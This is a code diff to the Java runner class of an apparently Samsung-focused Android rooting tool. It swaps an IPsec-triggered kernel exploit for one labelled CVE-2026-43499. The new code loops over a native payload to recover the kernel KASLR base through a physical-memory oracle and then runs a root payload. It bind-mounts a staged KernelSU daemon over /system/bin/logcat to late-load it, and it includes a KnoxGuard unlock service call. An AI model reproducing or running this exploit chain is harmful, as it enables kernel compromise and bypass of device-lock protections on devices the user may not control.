@@ -1,9 +1,7 @@
 package df.root;
 
 import android.content.Context;
-import android.net.IpSecAlgorithm;
-import android.net.IpSecManager;
-import android.net.IpSecTransform;
+import android.content.pm.ApplicationInfo;
 import android.os.SystemClock;
 
 import java.io.BufferedReader;
@@ -14,36 +12,43 @@ import java.io.IOException;
 import java.io.InputStream;
 import java.io.InputStreamReader;
 import java.io.OutputStream;
-import java.net.DatagramSocket;
-import java.net.InetAddress;
+import java.nio.charset.StandardCharsets;
 import java.nio.file.Files;
 import java.nio.file.Path;
 import java.nio.file.Paths;
-import java.security.SecureRandom;
-import java.util.ArrayList;
-import java.util.List;
+import java.util.Map;
 import java.util.concurrent.TimeUnit;
 import java.util.concurrent.atomic.AtomicBoolean;
+import java.util.regex.Matcher;
+import java.util.regex.Pattern;
 
 /**
- * Owns the exploit chain: sets up the IPsec trigger, hands control to the
- * native library and, once the chain has installed KernelSU, applies the
- * mount-master overlay so the freshly installed modules are visible to every
- * process.
+ * Owns the exploit chain. The CVE-2026-43499 GhostLock payload runs from the
+ * app's executable native library directory, recovers the virtual KASLR base
+ * through its physical oracle, and opens a root helper socket. That root
+ * helper then stages and late-loads the Samsung KernelSU daemon, after which
+ * the normal kernel su path takes over.
  */
 final class Runner {
-
-    static final int ICV_LEN = 16;
 
     private static final String TAG = "dfroot";
     private static final String KG_SERVICE = "knoxguard_service";
     private static final String KG_UNLOCK = "service call " + KG_SERVICE + " 35";
-    private static final String KG_STATE = "service call " + KG_SERVICE + " 29";
     private static final String KGTA_ASSET = "kgta_helper";
+    private static final String KSUD_ASSET = "ksud";
+    private static final String CVE_HELPER_LIB = "libcve43499root.so";
+    private static final String CVE_PAYLOAD_LIB = "libcve43499payload.so";
     private static final long OVERLAY_CLAIM_TIMEOUT_MS = 120000;
     private static final long OVERLAY_POLL_MS = 3000;
     private static final long OVERLAY_SU_TIMEOUT_MS = 3;
-    private static final SecureRandom RNG = new SecureRandom();
+    private static final int P0_MAX_ATTEMPTS = 8;
+    private static final long P0_BUDGET_MS = 480000L;
+    private static final long PAYLOAD_TIMEOUT_MS = 240000L;
+    private static final long LATE_LOAD_TIMEOUT_MS = 120000L;
+    private static final Pattern VIRTUAL_BASE = Pattern.compile(
+            "slide-kaslr-ok source=physical-data[^\\n]*base=([0-9a-fA-F]{16})");
+    private static final Pattern ANSI = Pattern.compile(
+            "\u001B\\[[0-?]*[ -/]*[@-~]");
 
     private static final AtomicBoolean CLAIMED = new AtomicBoolean(false);
     private static final AtomicBoolean OVERLAY_RUNNING = new AtomicBoolean(false);
@@ -195,102 +200,229 @@ final class Runner {
         }
         Context de = ctx.createDeviceProtectedStorageContext();
         File files = de.getFilesDir();
-        IpSecManager.UdpEncapsulationSocket encapSock = null;
-        IpSecManager.SecurityParameterIndex spiObj = null;
-        IpSecTransform transform = null;
-        DatagramSocket senderSock = null;
+        reporter.report("=== setup ===\n");
+
+        File ksud = new File(files, KSUD_ASSET);
+        if (!ksud.isFile() || ksud.length() == 0) {
+            stageAsset(de, KSUD_ASSET, true, files);
+        }
+        //noinspection ResultOfMethodCallIgnored
+        ksud.setReadable(true, false);
+        reporter.report("ksud staged to: " + ksud.getAbsolutePath()
+                + " (" + ksud.length() + " bytes) manager=" + managerPackage(ctx) + "\n");
+
+        ApplicationInfo info = ctx.getApplicationInfo();
+        File helper = new File(info.nativeLibraryDir, CVE_HELPER_LIB);
+        File payload = new File(info.nativeLibraryDir, CVE_PAYLOAD_LIB);
+        if (!helper.isFile()) {
+            throw new IOException(helper + " not found");
+        }
+        if (!payload.isFile()) {
+            throw new IOException(payload + " not found");
+        }
+        reporter.report("payload: " + payload.getAbsolutePath()
+                + " helper: " + helper.getAbsolutePath() + "\n");
+
+        File log = new File(files, "exploit.log");
+        reporter.report("\n=== exploit ===\n");
+
+        String virtualBase = null;
+        long p0Deadline = SystemClock.elapsedRealtime() + P0_BUDGET_MS;
+        for (int attempt = 1; attempt <= P0_MAX_ATTEMPTS; attempt++) {
+            if (SystemClock.elapsedRealtime() >= p0Deadline) {
+                reporter.report("[exploit] p0 budget exhausted after "
+                        + (attempt - 1) + " attempt(s)\n");
+                break;
+            }
+            //noinspection ResultOfMethodCallIgnored
+            log.delete();
+            reporter.report("[exploit] p0 virtual-base attempt " + attempt + "/"
+                    + P0_MAX_ATTEMPTS + "\n");
+            int rc = runPayload(helper, payload, log, reporter,
+                    "SLIDE_P0_OFFSET", "0",
+                    "P0_ONLY", "1",
+                    "EXPLOIT_ATTEMPTS", "1");
+            String output = readText(log, 512 * 1024);
+            String base = findVirtualBase(output);
+            if (rc == 0 && base != null) {
+                virtualBase = base;
+                break;
+            }
+            reporter.report("[exploit] p0 attempt " + attempt + " failed rc=" + rc + "\n");
+            if (attempt < P0_MAX_ATTEMPTS) {
+                sleepQuiet(2000L);
+            }
+        }
+        if (virtualBase == null) {
+            reporter.report("[exploit] could not recover the virtual KASLR base\n");
+            return -1;
+        }
+        reporter.report("[exploit] virtual KASLR base=0x" + virtualBase + "\n");
+
+        //noinspection ResultOfMethodCallIgnored
+        log.delete();
+        reporter.report("[exploit] running root payload\n");
+        int rc = runPayload(helper, payload, log, reporter,
+                "SLIDE_P0_OFFSET", "0",
+                "SLIDE_VIRTUAL_BASE", "0x" + virtualBase,
+                "EXPLOIT_ATTEMPTS", "1");
+        String output = readText(log, 512 * 1024);
+        boolean rooted = rc == 0
+                && output.contains("done=1 root=1")
+                && output.contains("exploit completed");
+        if (!rooted) {
+            reporter.report("[exploit] root payload failed rc=" + rc + "\n");
+            return -1;
+        }
+        reporter.report("[exploit] root helper socket armed\n");
+
+        int lateRc = lateLoadKsud(helper, ksud, ctx, reporter);
+        reporter.report("[exploit] late-load rc=" + lateRc + "\n");
+
+        boolean live = false;
+        RootProbe.Result probe = RootProbe.probe(5);
+        for (int i = 0; i < 15 && !live; i++) {
+            if (probe.live) {
+                live = true;
+                break;
+            }
+            sleepQuiet(1000L);
+            probe = RootProbe.probe(5);
+        }
+        if (!live) {
+            reporter.report("[exploit] su not live after late-load: " + probe.detail + "\n");
+            return -1;
+        }
+        reporter.report("[exploit] su live: " + probe.detail + "\n");
+        applyOverlay(ctx, reporter, 120000L);
+        return 0;
+    }
+
+    private static int runPayload(File helper, File payload, File log, IReporter reporter,
+                                  String... envPairs) throws Exception {
+        ProcessBuilder pb = new ProcessBuilder(
+                helper.getAbsolutePath(),
+                "--run-payload",
+                payload.getAbsolutePath(),
+                helper.getAbsolutePath(),
+                log.getAbsolutePath());
+        pb.redirectErrorStream(true);
+        Map<String, String> env = pb.environment();
+        env.put("EXPLOIT_ATTEMPT_TIMEOUT_SEC", "90");
+        for (int i = 0; i + 1 < envPairs.length; i += 2) {
+            env.put(envPairs[i], envPairs[i + 1]);
+        }
+        Process p = pb.start();
+        StreamDrain drain = new StreamDrain(p.getInputStream(), reporter);
+        drain.start();
+        boolean finished = p.waitFor(PAYLOAD_TIMEOUT_MS, TimeUnit.MILLISECONDS);
+        if (!finished) {
+            reporter.report("[exploit] payload process timed out\n");
+            p.destroyForcibly();
+            p.waitFor(5, TimeUnit.SECONDS);
+            drain.join(2000);
+            return -2;
+        }
+        drain.join(2000);
+        return p.exitValue();
+    }
+
+    private static int lateLoadKsud(File helper, File ksud, Context ctx, IReporter reporter)
+            throws Exception {
+        String manager = managerPackage(ctx);
+        String script = ""
+                + "set -e\n"
+                + "SRC='" + ksud.getAbsolutePath() + "'\n"
+                + "cp \"$SRC\" /data/local/tmp/.ksud-stage\n"
+                + "chmod 755 /data/local/tmp/.ksud-stage\n"
+                + "unshare -m sh -c 'mount -o bind /data/local/tmp/.ksud-stage /system/bin/logcat"
+                + " && exec /system/bin/logcat late-load"
+                + " --stage-from /data/local/tmp/.ksud-stage"
+                + " --ro-partitions --kmi android15-6.6 --allow-shell"
+                + " --package-name " + manager + "'\n";
+        ProcessBuilder pb = new ProcessBuilder(helper.getAbsolutePath(), "-c", script);
+        pb.redirectErrorStream(true);
+        Process p = pb.start();
+        StreamDrain drain = new StreamDrain(p.getInputStream(), reporter);
+        drain.start();
+        boolean finished = p.waitFor(LATE_LOAD_TIMEOUT_MS, TimeUnit.MILLISECONDS);
+        if (!finished) {
+            reporter.report("[exploit] late-load timed out\n");
+            p.destroyForcibly();
+            p.waitFor(5, TimeUnit.SECONDS);
+            drain.join(2000);
+            return -2;
+        }
+        drain.join(2000);
+        return p.exitValue();
+    }
+
+    private static String findVirtualBase(String output) {
+        Matcher matcher = VIRTUAL_BASE.matcher(output);
+        String found = null;
+        while (matcher.find()) {
+            found = matcher.group(1);
+        }
+        return found;
+    }
+
+    private static String readText(File file, int maxBytes) {
+        if (!file.isFile()) {
+            return "";
+        }
         try {
-            reporter.report("=== setup ===\n");
-            IpSecManager ipsec = (IpSecManager) ctx.getSystemService(Context.IPSEC_SERVICE);
-            if (ipsec == null) {
-                throw new IllegalStateException("no IPSEC_SERVICE");
-            }
-
-            encapSock = ipsec.openUdpEncapsulationSocket();
-            int encapPort = encapSock.getPort();
-            reporter.report("encap port: " + encapPort + "\n");
-
-            InetAddress loopback = InetAddress.getByName("127.0.0.1");
-            spiObj = ipsec.allocateSecurityParameterIndex(loopback);
-            int spiVal = spiObj.getSpi();
-            reporter.report("spi: 0x" + Integer.toHexString(spiVal) + "\n");
-
-            byte[] aesKey = new byte[32];
-            RNG.nextBytes(aesKey);
-
-            // Official DFRoot uses an encryption-only transform; the ESP
-            // packet is SPI + Seq + IV + ciphertext with no ICV.
-            IpSecAlgorithm enc = new IpSecAlgorithm(IpSecAlgorithm.CRYPT_AES_CBC, aesKey);
-
-            senderSock = new DatagramSocket();
-            int senderPort = senderSock.getLocalPort();
-            closeQuietly(senderSock);
-            senderSock = null;
-
-            transform = new IpSecTransform.Builder(ctx)
-                    .setEncryption(enc)
-                    .setIpv4Encapsulation(encapSock, senderPort)
-                    .buildTransportModeTransform(loopback, spiObj);
-
-            File ksud = new File(files, "ksud");
-            if (!ksud.isFile() || ksud.length() == 0) {
-                stageAsset(de, "ksud", true, files);
-            }
-            reporter.report("ksud staged to: " + ksud.getAbsolutePath()
-                    + " (" + ksud.length() + " bytes)\n");
-
-            File bootstrap = new File(files, "bootstrap");
-            stageNative(ctx, "libbootstrap.so", bootstrap);
-            String manager = managerPackage(ctx);
-            writeBootstrapConfig(new File(files, "bootstrap.conf"), manager, softReboot);
-            reporter.report("bootstrap staged: " + bootstrap.getAbsolutePath()
-                    + " manager=" + manager + "\n");
-
-            File bin = new File(ctx.getApplicationInfo().nativeLibraryDir, "libdfroot.so");
-            if (!bin.isFile()) {
-                throw new IOException(bin + " not found");
-            }
-            reporter.report("\n=== exploit ===\n");
-            int rc = runExploit(bin, reporter, encapPort, spiVal, aesKey, senderPort);
-            if (rc == 0) {
-                applyOverlay(ctx, reporter, 120000L);
-            }
-            return rc;
-        } finally {
-            closeQuietly(senderSock);
-            closeQuietly(transform);
-            closeQuietly(spiObj);
-            closeQuietly(encapSock);
+            byte[] all = Files.readAllBytes(file.toPath());
+            int start = Math.max(0, all.length - maxBytes);
+            return new String(all, start, all.length - start, StandardCharsets.UTF_8);
+        } catch (Throwable t) {
+            return "";
         }
     }
 
-    private static void stageNative(Context ctx, String srcName, File dest) throws IOException {
-        File src = new File(ctx.getApplicationInfo().nativeLibraryDir, srcName);
-        if (!src.isFile()) {
-            throw new IOException(src + " not found");
+    private static void sleepQuiet(long ms) {
+        try {
+            Thread.sleep(ms);
+        } catch (InterruptedException e) {
+            Thread.currentThread().interrupt();
         }
-        if (!dest.isFile() || dest.length() != src.length()) {
-            File tmp = new File(dest.getPath() + ".tmp");
-            try (InputStream in = new FileInputStream(src);
-                 OutputStream out = new FileOutputStream(tmp)) {
-                byte[] buf = new byte[65536];
+    }
+
+    private static final class StreamDrain extends Thread {
+        private final InputStream in;
+        private final IReporter reporter;
+
+        StreamDrain(InputStream in, IReporter reporter) {
+            this.in = in;
+            this.reporter = reporter;
+            setName("dfroot-drain");
+            setDaemon(true);
+        }
+
+        @Override
+        public void run() {
+            StringBuilder pending = new StringBuilder();
+            byte[] buf = new byte[4096];
+            try {
                 int n;
                 while ((n = in.read(buf)) > 0) {
-                    out.write(buf, 0, n);
+                    pending.append(new String(buf, 0, n, StandardCharsets.UTF_8));
+                    int nl;
+                    while ((nl = pending.indexOf("\n")) >= 0) {
+                        String line = pending.substring(0, nl);
+                        pending.delete(0, nl + 1);
+                        reporter.report(ANSI.matcher(line).replaceAll("") + "\n");
+                    }
+                    if (pending.length() > 65536) {
+                        reporter.report(ANSI.matcher(pending.toString()).replaceAll("") + "\n");
+                        pending.setLength(0);
+                    }
                 }
-            }
-            if (!tmp.renameTo(dest)) {
-                //noinspection ResultOfMethodCallIgnored
-                dest.delete();
-                if (!tmp.renameTo(dest)) {
-                    //noinspection ResultOfMethodCallIgnored
-                    tmp.delete();
-                    throw new IOException("rename failed: " + dest);
+                if (pending.length() > 0) {
+                    reporter.report(ANSI.matcher(pending.toString()).replaceAll("") + "\n");
                 }
+            } catch (Throwable ignored) {
             }
         }
-        //noinspection ResultOfMethodCallIgnored
-        dest.setExecutable(true, false);
     }
 
     private static String managerPackage(Context ctx) {
@@ -303,48 +435,6 @@ final class Runner {
             }
         }
         return managers[0];
-    }
-
-    private static void writeBootstrapConfig(File file, String manager, boolean softReboot)
-            throws IOException {
-        String body = "su_manager=" + manager + "\n"
-                + "soft_reboot=" + (softReboot ? "1" : "0") + "\n"
-                + "disable_modules=0\n";
-        try (OutputStream out = new FileOutputStream(file, false)) {
-            out.write(body.getBytes(java.nio.charset.StandardCharsets.UTF_8));
-        }
-    }
-
-    private static int runExploit(File bin, IReporter reporter, int encapPort, int spi,
-                                  byte[] aesKey, int senderPort) throws Exception {
-        List<String> cmd = new ArrayList<>();
-        cmd.add(bin.getAbsolutePath());
-        cmd.add("--encap-port");
-        cmd.add(String.valueOf(encapPort));
-        cmd.add("--sender-port");
-        cmd.add(String.valueOf(senderPort));
-        cmd.add("--spi");
-        cmd.add(Integer.toUnsignedString(spi));
-        cmd.add("--aes-key");
-        cmd.add(hex(aesKey));
-        ProcessBuilder pb = new ProcessBuilder(cmd);
-        pb.redirectErrorStream(true);
-        Process p = pb.start();
-        try (BufferedReader r = new BufferedReader(new InputStreamReader(p.getInputStream()))) {
-            String line;
-            while ((line = r.readLine()) != null) {
-                reporter.report(line + "\n");
-            }
-        }
-        return p.waitFor();
-    }
-
-    private static String hex(byte[] bytes) {
-        StringBuilder sb = new StringBuilder(bytes.length * 2);
-        for (byte b : bytes) {
-            sb.append(String.format("%02x", b & 0xff));
-        }
-        return sb.toString();
     }
 
     static void applyOverlay(Context ctx, IReporter reporter, long maxWaitMillis) {
